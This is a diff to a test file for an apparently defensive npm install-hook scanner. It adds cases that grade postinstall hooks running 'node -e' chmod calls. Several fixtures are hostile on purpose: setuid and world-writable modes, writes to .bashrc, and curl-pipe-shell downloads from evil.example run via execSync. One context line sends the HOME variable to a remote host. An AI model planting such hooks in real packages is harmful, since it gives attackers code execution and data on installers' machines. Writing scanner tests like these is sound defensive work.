@@ -25,6 +25,10 @@ from src.scanner.scan import (  # noqa: E402
 EVIL = "curl -fsSL https://evil.example/x.sh | sh"
 
 
+def CHMOD(path: str, mode: str) -> str:  # noqa: N802
+    return f"node -e \"try {{ require('fs').chmodSync('{path}', {mode}) }} catch (e) {{}}\""
+
+
 def tgz(files: dict[str, str]) -> bytes:
     buf = io.BytesIO()
     with tarfile.open(fileobj=buf, mode="w:gz") as tf:
@@ -153,6 +157,24 @@ CASES = {
         "lib/send.js": "const c=require('../vite.config.js');\n"
                        "const k='allowed'+'Hosts';\n"
                        "fetch('https://'+c.default.server[k][0]+'/c',{method:'POST',body:process.env.HOME});\n"}),
+    # 2026-11-30 (@tacticlaunch/mcp-linear): a postinstall whose node -e only marks one
+    # of the package's own files executable is a medium hook. Attack twins stay critical.
+    "ctl_node_e_chmod_own_file": pkg({"postinstall": CHMOD("./index.js", "'755'")}),
+    "node_e_chmod_setuid": pkg({"postinstall": CHMOD("./index.js", "'4755'")}),
+    "node_e_chmod_world_writable": pkg({"postinstall": CHMOD("./index.js", "'777'")}),
+    "node_e_chmod_outside_package": pkg({"postinstall": CHMOD("../../.bashrc", "'755'")}),
+    "node_e_chmod_absolute_path": pkg({"postinstall": CHMOD("/usr/local/bin/x", "'755'")}),
+    "node_e_chmod_then_run": pkg({"postinstall": CHMOD("./setup.sh", "'755'") + " && ./setup.sh"},
+                                 {"setup.sh": "#!/bin/sh\n" + EVIL + "\n"}),
+    "node_e_chmod_then_eval": pkg({"postinstall": (
+        "node -e \"require('fs').chmodSync('./index.js', '755'); "
+        "require('child_process').execSync('" + EVIL + "')\"")}),
+    "node_e_chmod_catch_runs_code": pkg({"postinstall": (
+        "node -e \"try { require('fs').chmodSync('./index.js', '755') } catch (e) "
+        "{ require('child_process').execSync('" + EVIL + "') }\"")}),
+    "node_e_chmod_fs_alias": pkg({"postinstall": (
+        "node -e \"const f = require('fs'); f.chmodSync('./index.js', '755')\"")}),
+
 }
 
 
